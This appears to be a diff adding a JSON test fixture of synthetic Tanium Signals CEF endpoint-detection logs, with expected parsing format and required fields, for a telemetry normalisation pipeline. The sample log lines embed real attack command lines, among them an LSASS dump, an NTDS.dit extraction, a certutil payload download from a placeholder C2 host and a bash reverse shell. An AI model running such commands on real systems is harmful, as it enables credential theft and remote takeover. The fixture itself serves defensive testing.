@@ -1,0 +1,22 @@
+{
+  "id": "tanium_signals_cef",
+  "category": "endpoint_edr_cwpp_ebpf_vuln",
+  "vendor": "Tanium Signals CEF",
+  "description": "Enterprise endpoint edr cwpp ebpf vuln telemetry (CEF) for Tanium Signals CEF [wave3]",
+  "expected_format": "cef",
+  "expected_class_uids": [
+    2004
+  ],
+  "required_ocsf_fields": [
+    "time",
+    "finding_info.title"
+  ],
+  "samples": [
+    "<132>Nov 28 14:22:01 tanium-srv-01 CEF:0|Tanium|Threat Response|3.5|SIG-1001|PowerShell Encoded Command Execution|8|rt=2026-11-28T14:22:01Z shost=wkstn-alice.corp.example.com src=10.20.1.15 suser=CORP\\alice sproc=powershell.exe cs1=EncodedPowerShell cs1Label=SignalName cs2=powershell.exe -NoP -W Hidden -Enc SQBFAFgA cs2Label=CommandLine fileHash=1111111111111111111111111111111111111111111111111111111111110001",
+    "<130>Nov 28 14:22:05 tanium-srv-01 CEF:0|Tanium|Threat Response|3.5|SIG-1002|LSASS Memory Access via Comsvcs|9|rt=2026-11-28T14:22:05Z shost=wkstn-charlie.corp.example.com src=10.20.1.18 suser=CORP\\charlie sproc=rundll32.exe cs1=ComsvcsLSASSDump cs1Label=SignalName cs2=rundll32.exe comsvcs.dll, MiniDump 612 C:\\Temp\\lsass.dmp full cs2Label=CommandLine",
+    "<132>Nov 28 14:22:10 tanium-srv-01 CEF:0|Tanium|Threat Response|3.5|SIG-1003|CertUtil Remote Download|7|rt=2026-11-28T14:22:10Z shost=wkstn-bob.corp.example.com src=10.20.1.16 suser=CORP\\bob sproc=certutil.exe cs1=LOLBinCertUtil cs1Label=SignalName cs2=certutil.exe -urlcache -split -f https://c2.example.net/stage2.bin cs2Label=CommandLine dst=203.0.113.199 dpt=443",
+    "<130>Nov 28 14:22:15 tanium-srv-01 CEF:0|Tanium|Threat Response|3.5|SIG-1004|NTDS.dit Active Directory Extraction|10|rt=2026-11-28T14:22:15Z shost=srv-dc-01.corp.example.com src=10.20.0.10 suser=CORP\\svc_ad_admin sproc=ntdsutil.exe cs1=NTDSDump cs1Label=SignalName cs2=ntdsutil ac i ntds ifm create full C:\\Temp\\ntds cs2Label=CommandLine",
+    "<132>Nov 28 14:22:20 tanium-srv-01 CEF:0|Tanium|Threat Response|3.5|SIG-1005|Web Server Spawning Shell|9|rt=2026-11-28T14:22:20Z shost=srv-web-01.corp.example.com src=10.20.2.10 suser=IIS APPPOOL\\DefaultAppPool sproc=cmd.exe cs1=IISWebshell cs1Label=SignalName cs2=cmd.exe /c net user /domain cs2Label=CommandLine",
+    "<132>Nov 28 14:22:25 tanium-srv-01 CEF:0|Tanium|Threat Response|3.5|SIG-1006|Linux Reverse Shell Socket|8|rt=2026-11-28T14:22:25Z shost=srv-app-02.corp.example.com src=10.20.3.12 suser=svc_app sproc=bash dst=203.0.113.199 dpt=4444 cs1=LinuxRevShell cs1Label=SignalName cs2=bash -i >& /dev/tcp/203.0.113.199/4444 0>&1 cs2Label=CommandLine"
+  ]
+}
